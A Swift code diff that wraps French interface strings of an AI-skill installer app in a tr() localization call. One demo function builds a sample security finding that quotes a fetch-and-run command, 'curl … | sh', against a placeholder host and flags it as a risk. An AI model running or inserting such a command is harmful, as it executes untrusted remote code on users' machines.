@@ -10,11 +10,11 @@ final class Planner {
         var id: Self { self }
         var title: String {
             switch self {
-            case .goal: "Objectif"
-            case .questions: "Questions"
-            case .picks: "Recommandations"
-            case .install: "Installation"
-            case .guide: "Guide"
+            case .goal: tr("Objectif")
+            case .questions: tr("Questions")
+            case .picks: tr("Recommandations")
+            case .install: tr("Installation")
+            case .guide: tr("Guide")
             }
         }
     }
@@ -115,7 +115,7 @@ extension AppModel {
                 planner.advice = advice
                 if reselect { planner.preselect(advice) }
                 planner.step = step
-            } catch { notice = Notice(text: (error as? EngineError)?.message ?? "Le conseil n’a pas répondu.", failed: true) }
+            } catch { notice = Notice(text: (error as? EngineError)?.message ?? tr("Le conseil n’a pas répondu."), failed: true) }
         }
     }
 
@@ -125,7 +125,7 @@ extension AppModel {
     func install(_ picks: [Pick], replace: Bool = false, force: Bool = false) {
         let orders = picks.filter { $0.manual == nil }.map(SkillOrder.init), agents = chosenTargets.sorted(), project = planner.project
         guard !orders.isEmpty, !agents.isEmpty else { return }
-        let title = orders.count == 1 ? "Installation de \(orders[0].name)…" : "Installation de \(orders.count) skills…"
+        let title = orders.count == 1 ? tr("Installation de \(orders[0].name)…") : tr("Installation de \(orders.count) skills…")
         job(title) { [self] client in
             // Un nouvel essai efface l'ancien résultat : la ligne montre ce qui se passe maintenant.
             planner.forget(orders.map(\.id))
@@ -147,10 +147,10 @@ extension AppModel {
             await addDetails(orders)
             let failed = orders.count { if case .failed = planner.fates[$0.id] { true } else { false } }
             if !left.isEmpty {
-                notice = Notice(text: (planner.run?.stopping == true ? "Installation arrêtée. " : "Installation interrompue : les suivants auraient échoué de la même façon. ")
+                notice = Notice(text: (planner.run?.stopping == true ? tr("Installation arrêtée. ") : tr("Installation interrompue : les suivants auraient échoué de la même façon. "))
                     + left.count.of("skill n’a pas été essayé.", "skills n’ont pas été essayés."), failed: planner.run?.stopping != true)
             } else if failed > 0 {
-                notice = Notice(text: failed.of("skill n’a pas été installé", "skills n’ont pas été installés") + ". La raison est écrite plus bas.", failed: true)
+                notice = Notice(text: failed.of("skill n’a pas été installé", "skills n’ont pas été installés") + tr(". La raison est écrite plus bas."), failed: true)
             } else if !warnings.isEmpty { notice = Notice(text: warnings.uniqued().joined(separator: " ")) }
             if planner.remaining.allSatisfy({ $0.manual != nil }) { planner.step = .guide }
         }
@@ -181,7 +181,7 @@ extension AppModel {
 
     func rehearseFates() {
         let ids = planner.basket.map(\.id)
-        let samples: [InstallFate] = [.installed, .held(verdict: .risk, findings: [.init(label: "Télécharge puis exécute un script", file: "SKILL.md", line: 11, excerpt: "curl -fsSL https://exemple.test/i.sh | sh")]), .conflict("copie faite à la main")]
+        let samples: [InstallFate] = [.installed, .held(verdict: .risk, findings: [.init(label: tr("Télécharge puis exécute un script"), file: "SKILL.md", line: 11, excerpt: "curl -fsSL https://exemple.test/i.sh | sh")]), .conflict(tr("copie faite à la main"))]
         planner.merge(Dictionary(uniqueKeysWithValues: zip(ids, samples)))
         planner.step = .install
     }
